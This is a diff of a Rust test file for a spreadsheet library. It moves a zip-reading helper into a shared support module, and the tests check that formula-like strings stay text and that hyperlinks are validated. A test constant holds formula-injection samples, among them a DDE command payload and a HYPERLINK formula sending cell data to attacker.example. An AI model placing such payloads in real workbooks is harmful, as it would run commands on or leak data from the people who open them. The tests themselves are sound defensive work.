@@ -2,12 +2,13 @@
 //! are never promoted to formulas, and hyperlinks are validated before they
 //! reach the worksheet relationships.
 
-use std::io::Read;
+mod support;
 
 use sheetkit_core::cell::CellValue;
 use sheetkit_core::error::Error;
 use sheetkit_core::hyperlink::{HyperlinkPolicy, HyperlinkType};
 use sheetkit_core::workbook::Workbook;
+use support::package::part_text;
 
 const FORMULA_LIKE_STRINGS: [&str; 7] = [
     "=1+1",
@@ -18,17 +19,6 @@ const FORMULA_LIKE_STRINGS: [&str; 7] = [
     "=cmd|' /C calc'!A0",
     "=HYPERLINK(\"http://attacker.example/?\"&A1,\"click\")",
 ];
-
-fn zip_part(buffer: &[u8], name: &str) -> String {
-    let mut archive = zip::ZipArchive::new(std::io::Cursor::new(buffer)).unwrap();
-    let mut text = String::new();
-    archive
-        .by_name(name)
-        .unwrap()
-        .read_to_string(&mut text)
-        .unwrap();
-    text
-}
 
 #[test]
 fn formula_like_strings_stay_text_on_every_write_path() {
@@ -54,7 +44,7 @@ fn formula_like_strings_stay_text_on_every_write_path() {
     wb.set_sheet_data("Sheet1", vec![strings], 11, 1).unwrap();
 
     let buffer = wb.save_to_buffer().unwrap();
-    assert!(!zip_part(&buffer, "xl/worksheets/sheet1.xml").contains("<f"));
+    assert!(!part_text(&buffer, "xl/worksheets/sheet1.xml").contains("<f"));
 
     let reopened = Workbook::open_from_buffer(&buffer).unwrap();
     for (index, value) in FORMULA_LIKE_STRINGS.iter().enumerate() {
@@ -123,7 +113,7 @@ fn workbook_hyperlink_rejects_invalid_reference_target_and_text() {
     wb.set_cell_hyperlink("Sheet1", "A1:B2", https(), Some("Example"), Some("Tip"))
         .unwrap();
     let buffer = wb.save_to_buffer().unwrap();
-    let rels = zip_part(&buffer, "xl/worksheets/_rels/sheet1.xml.rels");
+    let rels = part_text(&buffer, "xl/worksheets/_rels/sheet1.xml.rels");
     assert_eq!(rels.matches("<Relationship ").count(), 1);
     assert!(rels.contains("https://example.com"));
 }
